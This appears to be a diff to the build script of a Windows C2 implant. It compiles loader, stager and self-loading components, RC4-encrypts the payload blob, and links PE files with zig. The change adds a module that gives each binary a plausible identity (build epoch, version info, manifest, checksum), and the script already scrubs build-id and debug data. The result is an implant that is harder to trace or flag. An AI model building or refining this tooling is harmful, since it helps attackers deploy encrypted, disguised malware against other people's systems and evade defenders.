@@ -39,12 +39,14 @@ RELEASE_LDFLAGS="-Wl,--gc-sections -Wl,-s"
 
 # zig's driver adds /Brepro for optimized PE links, which leaves a .buildid
 # section even with -Wl,-s. Clear its name/data and the debug directory after
-# linking. objcopy is deliberately not used: its PE section removal produces
-# images Windows rejects as invalid.
+# linking, then write the real build epoch, VERSIONINFO/asInvoker-manifest
+# resource tree, and final checksum the module preflight requires. objcopy is
+# deliberately not used: its PE section removal produces images Windows rejects
+# as invalid.
 strip_image() {
 	local file="$1"
 	if [[ -n "${PACK_OUT:-}" && -x "./$PACK_OUT" ]]; then
-		"./$PACK_OUT" scrub "$file" || true
+		"./$PACK_OUT" scrub "$file"
 	fi
 }
 
@@ -413,6 +415,8 @@ cp "$SCRIPT_DIR"/loader.c "$SCRIPT_DIR"/selfload.c "$SCRIPT_DIR"/stager.c "$SCRI
 	"$SCRIPT_DIR"/wide.h "$SCRIPT_DIR"/loader_compat.c \
 	"$SCRIPT_DIR"/../../c_agent/src/freestanding/rc4.c \
 	"$SCRIPT_DIR"/../common/ntsys.c "$SCRIPT_DIR"/../common/ntsys.h \
+	"$SCRIPT_DIR"/../../c_agent/src/pe_identity/pe_identity.c \
+	"$SCRIPT_DIR"/../../c_agent/src/pe_identity/pe_identity.h \
 	"$BUILDDIR"/
 cp "$C2_WIN"/api.c "$C2_WIN"/api.h "$C2_WIN"/api_hash.h \
 	"$C2_WIN"/api_registry.h "$C2_WIN"/ndll.c "$C2_WIN"/ndll.h \
@@ -491,14 +495,14 @@ link_pe() {
 	[[ "$dll" == 1 ]] && dll_flag=(-DLL -EXPORT:Run)
 	"$ZIG_BIN" lld-link -lldmingw -NOLOGO -NODEFAULTLIB -MACHINE:"$machine" \
 		-STACK:1048576 -TIMESTAMP:0 -NOIMPLIB -SUBSYSTEM:"$subsystem" \
-		-ENTRY:"$entry" "${dll_flag[@]}" -OUT:"$out" "$@" $C2_OBJS
+		-ENTRY:"$entry" ${dll_flag[@]+"${dll_flag[@]}"} -OUT:"$out" "$@" $C2_OBJS
 }
 
 # ---- RC4-encrypt the blob + write key.bin (host-native helper) ----
 # MinGW's gcc driver appends .exe to extension-less -o names, so pick the
 # actual binary name instead of assuming ./pack.
 PACK_OUT="pack"
-"$HOSTCC" -O2 -Wall -o "$PACK_OUT" pack.c rc4.c
+"$HOSTCC" -O2 -Wall -o "$PACK_OUT" pack.c pe_identity.c rc4.c
 if [[ ! -x "$PACK_OUT" && -x "pack.exe" ]]; then
 	PACK_OUT="pack.exe"
 fi
